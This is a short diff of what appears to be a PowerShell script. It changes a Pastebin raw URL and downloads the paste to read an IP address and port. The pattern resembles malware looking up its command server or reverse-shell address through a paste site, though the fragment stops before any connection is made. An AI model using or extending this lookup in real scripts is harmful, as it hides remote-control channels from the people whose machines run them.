@@ -1,4 +1,4 @@
-$PastebinRawUrl = 'https://pastebin.com/raw/b9j9rc8N'
+$PastebinRawUrl = 'https://pastebin.com/raw/c8i6BuhM'
 $PastebinContent = Invoke-RestMethod -Uri $PastebinRawUrl
 
 # Split the content into IP address and port
